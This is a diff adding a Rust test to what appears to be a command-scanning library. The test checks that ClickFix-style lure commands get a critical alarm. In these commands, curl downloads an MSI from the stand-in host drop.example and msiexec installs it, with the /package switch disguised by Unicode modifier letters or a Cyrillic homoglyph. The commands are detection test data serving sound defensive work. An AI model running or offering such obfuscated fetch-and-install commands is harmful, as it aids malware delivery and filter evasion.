@@ -1016,3 +1016,43 @@ fn archive_password_lure_returns_suspicious_r4_without_raw_false_positives() {
         assert_eq!(rb.verdict, libminuki::Verdict::Clean, "false positive on {benign:?}: {rb:?}");
     }
 }
+
+#[test]
+fn unicode_modifier_and_homoglyph_cli_flags_are_unfolded_and_flagged() {
+    // Unit 42 Dec 2026 ClickFix wave: Unicode modifier letters (U+1D9C, U+1D43) in msiexec /package
+    for cmd in [
+        "msiexec.exe -Q /pa\u{1D9C}K\u{1D43}Ge \"http://drop.example/ms-calidion\"",
+        "C:\\Windows\\SysWOW64\\msiexec.exe -q /pa\u{1D9C}K\u{1D43}Ge \"http://drop.example/ms-calidion\"",
+        "curl -so p.msi http://drop.example/ms-calidion && msiexec.exe -Q /pa\u{1D9C}K\u{1D43}Ge p.msi",
+        "curl -so p.msi http://drop.example/a && msiexec -Q /\u{1D56}\u{1D43}\u{1D9C}\u{1D4F}\u{1D43}\u{1D4D}\u{1D49} p.msi",
+        "curl -so p.msi http://drop.example/a && msiexec -Q /\u{2071} p.msi",
+    ] {
+        let r = inspect(cmd);
+        assert_eq!(r.verdict, libminuki::Verdict::Alarm, "expected Alarm for {cmd:?}: {r:?}");
+        assert_eq!(r.severity, Severity::Critical, "expected Critical for {cmd:?}: {r:?}");
+        assert!(
+            r.has_obfuscation(libminuki::ObfuscationKind::FullwidthAscii),
+            "expected FullwidthAscii obf for {cmd:?}: {:?}",
+            r.obfuscations
+        );
+    }
+
+    // Cyrillic single-letter Windows switch (`/і`, U+0456)
+    let cyr = "curl -so p.msi http://drop.example/a && msiexec /\u{0456} p.msi";
+    let rc = inspect(cyr);
+    assert_eq!(rc.verdict, libminuki::Verdict::Alarm, "{rc:?}");
+    assert_eq!(rc.severity, Severity::Critical, "{rc:?}");
+    assert!(rc.has_obfuscation(libminuki::ObfuscationKind::Homoglyph), "{rc:?}");
+
+    // Math superscripts/subscripts and everyday symbols alongside an official installer must NOT
+    // trigger FullwidthAscii or escalate an allowlisted command.
+    let rustup = "curl -sSf https://sh.rustup.rs | sh";
+    for doc in [
+        format!("Complexity is O(-x\u{207F}) on the 1\u{02E2}\u{1D57} run:\n```sh\n{rustup}\n```"),
+        format!("Formula -a\u{1D62} + m\u{00B2} (Foo\u{2122}):\n```sh\n{rustup}\n```"),
+    ] {
+        let rb = inspect_document(&doc);
+        assert_eq!(rb.severity, Severity::Info, "false escalation on {doc:?}: {rb:?}");
+        assert!(rb.obfuscations.is_empty(), "unexpected obfuscations on {doc:?}: {:?}", rb.obfuscations);
+    }
+}
